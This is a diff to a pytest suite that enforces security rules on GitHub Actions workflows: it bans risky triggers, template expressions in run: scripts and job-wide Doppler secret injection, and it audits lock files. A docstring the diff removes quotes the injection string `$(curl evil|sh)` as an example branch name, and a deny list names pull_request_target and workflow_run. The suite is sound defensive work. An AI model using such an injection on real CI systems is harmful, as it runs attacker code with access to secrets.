@@ -13,8 +13,12 @@ fix - a check that cannot fail is decoration.
 
 from __future__ import annotations
 
+import json
 import re
+import subprocess
+import sys
 from pathlib import Path
+from tempfile import TemporaryDirectory
 
 import pytest
 import yaml
@@ -24,7 +28,14 @@ WORKFLOWS = REPO / ".github" / "workflows"
 ACTIONS = REPO / ".github" / "actions"
 README = REPO / "README.md"
 
-WORKFLOW_FILES = sorted(WORKFLOWS.glob("*.yml"))
+WORKFLOW_EXTENSIONS = frozenset({".yml", ".yaml"})
+
+
+def workflow_files(directory: Path = WORKFLOWS) -> list[Path]:
+    return sorted(p for p in directory.iterdir() if p.is_file() and p.suffix.lower() in WORKFLOW_EXTENSIONS)
+
+
+WORKFLOW_FILES = workflow_files()
 ACTION_FILES = sorted(ACTIONS.glob("*/action.yml"))
 # Every workflow a caller may `uses:`. Most rules below apply to all of them.
 REUSABLE = [
@@ -67,11 +78,13 @@ REUSABLE = [
 # so a callable workflow that needs no secret is not held to them; it is held
 # to everything else, and it must not grow a fetch without joining this list.
 # python-docker-release.yml forwards to container-release.yml and fetches nothing itself.
+# python-ci.yml uploads coverage to Codecov over OIDC and fetches nothing from Doppler.
 DOPPLER = [
     p
     for p in REUSABLE
     if p.name
     not in (
+        "python-ci.yml",
         "dependabot-auto-merge.yml",
         "bash-ci.yml",
         "arduino-ci.yml",
@@ -157,7 +170,7 @@ def all_steps(path: Path):
 
 def test_there_is_something_to_check():
     assert len(REUSABLE) == 29, "expected the twenty-nine callable workflows"
-    assert len(DOPPLER) == 6, "expected six of them to fetch CI secrets"
+    assert len(DOPPLER) == 5, "expected five of them to fetch CI secrets"
     assert [p.name for p in LANGUAGE_CI] == [
         "arduino-ci.yml",
         "bash-ci.yml",
@@ -213,9 +226,53 @@ def test_reusable_workflows_never_reference_this_repository_by_branch(path):
         assert not uses.startswith(SELF), f"{path.name} references {uses}; inline the steps so the caller's pin holds"
 
 
+DISALLOWED_TRIGGERS = frozenset({"pull_request_target", "workflow_run"})
+
+
+def disallowed_triggers(doc: dict) -> set[str]:
+    trig = triggers(doc)
+    if isinstance(trig, dict):
+        names = set(trig)
+    elif isinstance(trig, list):
+        names = set(trig)
+    elif isinstance(trig, str):
+        names = {trig}
+    else:
+        names = set()
+    return names & DISALLOWED_TRIGGERS
+
+
 @pytest.mark.parametrize("path", WORKFLOW_FILES, ids=lambda p: p.name)
 def test_no_workflow_uses_pull_request_target(path):
-    assert "pull_request_target" not in triggers(load(path))
+    found = sorted(disallowed_triggers(load(path)))
+    assert not found, f"{path.name} uses disallowed trigger(s): {', '.join(found)}"
+
+
+def test_disallowed_triggers_rejects_workflow_run_and_pull_request_target():
+    assert disallowed_triggers(yaml.safe_load("on: workflow_run\n")) == {"workflow_run"}
+    assert disallowed_triggers(yaml.safe_load("on: [push, workflow_run]\n")) == {"workflow_run"}
+    assert disallowed_triggers(yaml.safe_load("on:\n  workflow_run:\n    workflows: [CI]\n")) == {"workflow_run"}
+    assert disallowed_triggers(yaml.safe_load("on: pull_request_target\n")) == {"pull_request_target"}
+    assert disallowed_triggers(yaml.safe_load("on: [pull_request, push]\n")) == set()
+
+
+def test_workflow_files_collects_yaml_workflows_and_rejects_disallowed_triggers(tmp_path):
+    (tmp_path / "example.yaml").write_text("on: workflow_run\n")
+    (tmp_path / "pr-target.yaml").write_text("on:\n  pull_request_target:\n")
+    (tmp_path / "upper.YAML").write_text("on: [push, workflow_run]\n")
+    (tmp_path / "ok.yml").write_text("on: push\n")
+    (tmp_path / "README.md").write_text("not a workflow\n")
+    (tmp_path / "ignored.yaml").mkdir()
+
+    collected = workflow_files(tmp_path)
+    assert [p.name for p in collected] == ["example.yaml", "ok.yml", "pr-target.yaml", "upper.YAML"]
+
+    rejected = {p.name: disallowed_triggers(load(p)) for p in collected if disallowed_triggers(load(p))}
+    assert rejected == {
+        "example.yaml": {"workflow_run"},
+        "pr-target.yaml": {"pull_request_target"},
+        "upper.YAML": {"workflow_run"},
+    }
 
 
 # --- permissions ------------------------------------------------------------
@@ -490,22 +547,22 @@ def test_every_actionlint_job_allows_the_pypi_hosts_its_pipx_install_needs(path)
 
 # --- script injection -------------------------------------------------------
 
-UNTRUSTED = re.compile(r"\$\{\{\s*(github\.event\.|github\.head_ref|github\.ref_name|env\.|inputs\.)")
+ANY_EXPRESSION = re.compile(r"\$\{\{")
 
 
 @pytest.mark.parametrize("path", WORKFLOW_FILES + ACTION_FILES, ids=lambda p: str(p.relative_to(REPO)))
 def test_no_run_block_interpolates_untrusted_context(path):
-    """A branch named `$(curl evil|sh)` is a valid branch name.
+    """No template expression belongs in a `run:` script.
 
-    Values, including every caller-supplied command, go through env: and are
-    read by the shell as data. `bash -c "$COMMAND"` is the one sanctioned way
-    to run a caller's command string.
+    Values, including every caller-supplied command, context field and output,
+    go through env: and are read by the shell as data. `bash -c "$COMMAND"` is
+    the one sanctioned way to run a caller's command string.
     """
     for job_name, step in all_steps(path):
         body = step.get("run")
         if not isinstance(body, str):
             continue
-        found = UNTRUSTED.search(body)
+        found = ANY_EXPRESSION.search(body)
         assert not found, f"{path.relative_to(REPO)}: job {job_name!r} interpolates {found.group(0)!r} into run:"
 
 
@@ -520,18 +577,61 @@ def doppler_script(path: Path) -> list[str]:
 
 
 def test_the_inlined_doppler_script_matches_the_composite_action():
-    """Seven bodies, one source: the composite action, and a copy that drifts from it is a bug."""
+    """Six bodies, one source: the composite action, and a copy that drifts from it is a bug."""
     composite = doppler_script(ACTIONS / "doppler-secrets" / "action.yml")
     assert len(composite) == 1
     copies = {path.name: doppler_script(path) for path in DOPPLER}
     assert copies == {
-        "python-ci.yml": [composite[0]],
         "tofu-ci.yml": [composite[0]],
         "container-release.yml": [composite[0]],
         "security.yml": [composite[0]],
         "project-sync.yml": [composite[0]],
         "repin.yml": [composite[0]],
     }, "an inlined Doppler script differs from .github/actions/doppler-secrets/action.yml"
+
+
+# Jobs where the caller's own command reads arbitrary credentials from Doppler through the job environment.
+# Every other Doppler fetch keeps `inject-env-vars: false` and passes only the named step output where needed.
+ALLOWED_DOPPLER_INJECT_ENV = {("tofu-ci.yml", "plan")}
+
+
+def doppler_inject_env_violations(path: Path, doc: dict) -> list[str]:
+    found = []
+    for job_name, job in jobs(doc).items():
+        for step in steps_of(job):
+            if not str(step.get("uses", "")).startswith("dopplerhq/secrets-fetch-action@"):
+                continue
+            with_ = step.get("with") or {}
+            injects = with_.get("inject-env-vars", True)
+            if (path.name, job_name) in ALLOWED_DOPPLER_INJECT_ENV:
+                if injects is not True:
+                    found.append(
+                        f"{path.name}: job {job_name!r} is exempt from inject-env-vars: false but does not inject"
+                    )
+            else:
+                if injects is not False:
+                    found.append(
+                        f"{path.name}: job {job_name!r} fetches Doppler secrets into GITHUB_ENV; "
+                        "set `inject-env-vars: false` and pass only the needed step output"
+                    )
+    return found
+
+
+@pytest.mark.parametrize("path", WORKFLOW_FILES, ids=lambda p: p.name)
+def test_doppler_fetches_do_not_inject_env_vars_into_subsequent_steps(path):
+    """A job-wide Doppler fetch leaks every secret in the config to every step that follows it."""
+    assert doppler_inject_env_violations(path, load(path)) == []
+
+
+def test_the_doppler_inject_env_guard_bites():
+    step_default = {"uses": "dopplerhq/secrets-fetch-action@" + "0" * 40, "with": {"doppler-project": "ci"}}
+    step_true = {"uses": "dopplerhq/secrets-fetch-action@" + "0" * 40, "with": {"inject-env-vars": True}}
+    step_false = {"uses": "dopplerhq/secrets-fetch-action@" + "0" * 40, "with": {"inject-env-vars": False}}
+    assert doppler_inject_env_violations(WORKFLOWS / "security.yml", {"jobs": {"snyk": {"steps": [step_default]}}})
+    assert doppler_inject_env_violations(WORKFLOWS / "security.yml", {"jobs": {"snyk": {"steps": [step_true]}}})
+    assert doppler_inject_env_violations(WORKFLOWS / "security.yml", {"jobs": {"snyk": {"steps": [step_false]}}}) == []
+    assert doppler_inject_env_violations(WORKFLOWS / "tofu-ci.yml", {"jobs": {"plan": {"steps": [step_true]}}}) == []
+    assert doppler_inject_env_violations(WORKFLOWS / "tofu-ci.yml", {"jobs": {"plan": {"steps": [step_false]}}})
 
 
 @pytest.mark.parametrize("path", DOPPLER, ids=lambda p: p.name)
@@ -939,6 +1039,88 @@ def test_security_defaults_are_neutral_where_they_can_be():
     assert names.index("Audit pinned dependencies (pip-audit)") < names.index("Audit dependencies (audit-command)")
 
 
+def test_security_self_scans_python_and_actions():
+    inputs = jobs(load(WORKFLOWS / "security-self.yml"))["security"]["with"]
+    assert set(inputs["codeql-languages"].split(",")) == {"python", "actions"}
+
+
+def test_security_self_keeps_the_dev_dependency_audit():
+    inputs = jobs(load(WORKFLOWS / "security-self.yml"))["security"]["with"]
+    assert inputs["pip-audit-requirements"] == "requirements-dev.txt"
+    assert "pip-audit-continue-on-error" not in inputs
+    assert "audit-continue-on-error" not in inputs
+
+
+def _security_self_locks():
+    return [
+        "fixture/requirements.txt",
+        *sorted(str(p.relative_to(REPO)) for p in REPO.glob(".github/requirements/*.txt")),
+    ]
+
+
+def run_lock_audit(command, fail_pin=""):
+    with TemporaryDirectory() as directory:
+        stub = Path(directory) / "pip-audit"
+        stub.write_text(
+            """#!/usr/bin/env python3
+import json, os, sys
+from pathlib import Path
+
+path = Path(sys.argv[2])
+pins = path.read_text().splitlines()
+print(json.dumps([sys.argv[1:], path.stat().st_mode & 0o777, pins]))
+sys.exit(os.environ["FAIL_PIN"] in pins)
+"""
+        )
+        stub.chmod(0o700)
+        result = subprocess.run(
+            command,
+            cwd=REPO,
+            env={
+                "PATH": f"{directory}:{Path(sys.executable).parent}",
+                "FAIL_PIN": fail_pin,
+                "PYTHONDONTWRITEBYTECODE": "1",
+            },
+            capture_output=True,
+            text=True,
+            timeout=10,
+        )
+        calls = {}
+        for line in result.stdout.splitlines():
+            if line.startswith("Auditing "):
+                lock = line.removeprefix("Auditing ")
+                calls[lock] = []
+            else:
+                args, mode, pins = json.loads(line)
+                assert args == ["--requirement", args[1], "--strict", "--no-deps", "--disable-pip"]
+                assert mode == 0o600
+                assert not Path(args[1]).parent.exists(), "temporary audit directory leaked"
+                assert pins
+                names = [re.sub(r"[-_.]+", "-", pin.split("==")[0].lower()) for pin in pins]
+                assert len(names) == len(set(names))
+                calls[lock].append(pins)
+        return result, calls
+
+
+@pytest.mark.parametrize("fail_pin", ["", "numpy==2.4.6"])
+def test_security_self_audits_fixture_and_every_tool_lock(fail_pin):
+    command = jobs(load(WORKFLOWS / "security-self.yml"))["security"]["with"]["audit-command"]
+    result, calls = run_lock_audit(["/bin/bash", "-eo", "pipefail", "-c", command], fail_pin)
+    assert result.returncode == int(bool(fail_pin)), result.stderr
+    assert list(calls) == _security_self_locks()
+    for lock, batches in calls.items():
+        # Read the generated pins independently, including every Python and platform branch.
+        expected = re.findall(r"^([\w.-]+)(?:\[[^\]]+\])?==([^\s;]+)", (REPO / lock).read_text(), re.M)
+        assert sorted(pin for batch in batches for pin in batch) == sorted(f"{n}=={v}" for n, v in expected), lock
+
+
+def test_security_audit_command_runs_through_environment():
+    audit = jobs(load(WORKFLOWS / "security.yml"))["dependency-audit"]
+    step = next(s for s in steps_of(audit) if s.get("name") == "Audit dependencies (audit-command)")
+    assert step["env"]["COMMAND"] == "${{ inputs.audit-command }}"
+    assert step["run"] == 'bash -eo pipefail -c "$COMMAND"'
+
+
 def test_snyk_open_source_scans_a_freeze_of_the_installed_environment():
     """Snyk's pip resolver refuses a universal lock (markers for other Pythons leave
     uninstalled lines; exit 2, "Missing required packages"). The step scans what the
@@ -1217,10 +1399,12 @@ def dogfood_callers():
 
 
 def test_the_old_release_name_forwards_everything_to_container_release():
-    """A caller pinned to python-docker-release.yml must see no difference: same inputs, defaults, secret, outputs."""
+    """The legacy wrapper keeps its audit default and forwards every input unchanged."""
     thin = triggers(load(WORKFLOWS / "python-docker-release.yml"))["workflow_call"]
     real = triggers(load(WORKFLOWS / "container-release.yml"))["workflow_call"]
-    assert thin["inputs"] == real["inputs"], "an input, default or description differs between the two names"
+    policy = real["inputs"]["egress-policy"]
+    assert policy["default"] == "block"
+    assert thin["inputs"] == {**real["inputs"], "egress-policy": {**policy, "default": "audit"}}
     assert thin["secrets"] == real["secrets"]
     assert set(thin["outputs"]) == set(real["outputs"])
     job = jobs(load(WORKFLOWS / "python-docker-release.yml"))["release"]
@@ -1524,7 +1708,7 @@ AWS_EXCEPTIONS = {
 
 def test_no_other_default_allow_list_names_an_amazonaws_host():
     seen, with_aws = 0, set()
-    for path in sorted(WORKFLOWS.glob("*.yml")):
+    for path in WORKFLOW_FILES:
         trig = triggers(load(path))
         call = trig.get("workflow_call") if isinstance(trig, dict) else None
         inputs = (call or {}).get("inputs") or {}
